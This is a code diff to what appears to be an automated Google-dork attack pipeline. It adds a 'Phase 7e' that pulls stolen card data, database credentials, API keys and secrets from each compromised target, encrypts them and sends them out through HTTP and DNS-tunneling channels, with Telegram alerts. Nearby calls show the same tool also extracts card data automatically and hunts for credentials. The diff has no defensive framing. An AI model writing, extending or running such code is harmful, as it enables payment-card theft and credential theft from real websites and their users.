@@ -57,6 +57,12 @@ from crlf_scanner import CRLFScanner, CRLFResult
 from auto_dumper import AutoDumper, ParsedDumpData
 from dump_parser import DumpParser
 
+# Phase 7e: Exfiltration modules
+from exfil_dns import DNSExfiltrator, DNSCovertChannel
+from exfil_http import HTTPExfiltrator
+from exfil_oob import WebhookExfiltrator, BlindExfiltrator
+from exfil_crypto import ExfilCrypto, ExfilObfuscation
+
 
 class MadyDorkerPipeline:
     """Main v7.1 pipeline: Generate → Search → Detect → Exploit → Dump → Report.
@@ -121,6 +127,14 @@ class MadyDorkerPipeline:
         # Auto-reporting (Phase 7a/7b/7c)
         self._bot = None
         self._report_chat_id = None
+        
+        # Phase 7e: Exfiltration modules
+        self.exfil_crypto = ExfilCrypto()
+        self.dns_exfil = DNSExfiltrator()
+        self.http_exfil = HTTPExfiltrator()
+        self.dns_c2 = DNSCovertChannel()
+        self._exfil_enabled = True  # Enable auto-exfiltration
+        self._exfil_endpoint = None  # Will be set via Telegram
         
         # Pipeline state
         self.running = False
@@ -251,6 +265,9 @@ class MadyDorkerPipeline:
             await self._auto_card_data_extraction(url)
             await self._auto_database_credential_hunter(url)
             await self._auto_llm_payload_generation(url)
+            
+            # ═══════ PHASE 7e: Autonomous Data Exfiltration ═══════
+            await self._auto_exfiltrate_sensitive_data(url)
         
         except Exception as e:
             self.logger.error(f"[Pipeline] Error processing {url}: {e}")
@@ -805,6 +822,109 @@ class MadyDorkerPipeline:
                 )
         except Exception as e:
             self.logger.debug(f"[Pipeline] Report group send failed: {e}")
+    
+    # ═════════════ PHASE 7e: AUTONOMOUS DATA EXFILTRATION ═════════════
+    
+    async def _auto_exfiltrate_sensitive_data(self, url: str):
+        """Automatically exfiltrate discovered sensitive data.
+        
+        Detects extracted data (cards, credentials, dumps) and exfiltrates via:
+        - Encrypted HTTP
+        - DNS tunneling
+        - OOB callbacks
+        """
+        try:
+            if not self._exfil_enabled:
+                return
+            
+            self.logger.info(f"[Phase 7e] Checking for exfiltratable data from {url}")
+            
+            # Query database for recently extracted data
+            try:
+                findings = self.db.get_findings(
+                    target=url,
+                    limit=10,
+                    order_by="timestamp DESC"
+                )
+            except:
+                findings = []
+            
+            if not findings:
+                return
+            
+            # Filter for sensitive data types
+            sensitive_types = ["card_data", "database_credentials", "api_keys", "secrets"]
+            exfil_data = []
+            
+            for finding in findings:
+                if finding.get("type") in sensitive_types:
+                    exfil_data.append(finding)
+            
+            if not exfil_data:
+                return
+            
+            self.logger.info(f"[Phase 7e] Found {len(exfil_data)} sensitive items to exfiltrate")
+            
+            # Serialize data to bytes
+            import json
+            payload = json.dumps(exfil_data).encode()
+            
+            # Encrypt and compress
+            encrypted_package = await self.exfil_crypto.secure_package(payload)
+            
+            # Store exfil session
+            session_id = ExfilObfuscation.generate_session_id()
+            
+            # Exfiltration via multiple channels (parallel attempts)
+            tasks = []
+            
+            # 1. HTTP exfiltration if endpoint is configured
+            if self._exfil_endpoint:
+                self.http_exfil.exfil_url = self._exfil_endpoint
+                tasks.append(self.http_exfil.exfiltrate_via_params(payload, session_id))
+            
+            # 2. DNS tunneling (always available)
+            tasks.append(self.dns_exfil.exfiltrate(payload, session_id))
+            
+            # Run exfiltration attempts in parallel
+            if tasks:
+                results = await asyncio.gather(*tasks, return_exceptions=True)
+                
+                for result in results:
+                    if isinstance(result, dict):
+                        self.logger.info(f"[Phase 7e] Exfil result: {result.get('method')} - {result.get('status', 'unknown')}")
+                        
+                        # Store exfil record
+                        self.db.add_finding({
+                            "type": "exfiltration",
+                            "target": url,
+                            "category": "DATA_EXFIL",
+                            "severity": "critical",
+                            "description": f"Data exfiltrated: {result.get('method', 'unknown')}",
+                            "payload": encrypted_package[:100],
+                            "timestamp": datetime.now().isoformat(),
+                            "dork": None,
+                            "auto_detected": True,
+                            "session_id": session_id
+                        })
+                        
+                        # Alert to group
+                        if hasattr(self, '_report_chat_id') and self._report_chat_id:
+                            try:
+                                alert = (
+                                    f"📤 <b>DATA EXFILTRATED</b>\n\n"
+                                    f"<b>Items:</b> {len(exfil_data)}\n"
+                                    f"<b>Method:</b> {result.get('method', 'unknown').upper()}\n"
+                                    f"<b>Target:</b> <code>{url[:60]}</code>\n"
+                                    f"<b>Session:</b> {session_id}\n"
+                                    f"<b>Status:</b> {result.get('status', 'unknown')}"
+                                )
+                                await self._send_to_report_group_safe(alert)
+                            except:
+                                pass
+        
+        except Exception as e:
+            self.logger.debug(f"[Phase 7e] Auto-exfil error: {e}")
     
     def pause(self):
         """Pause the pipeline."""
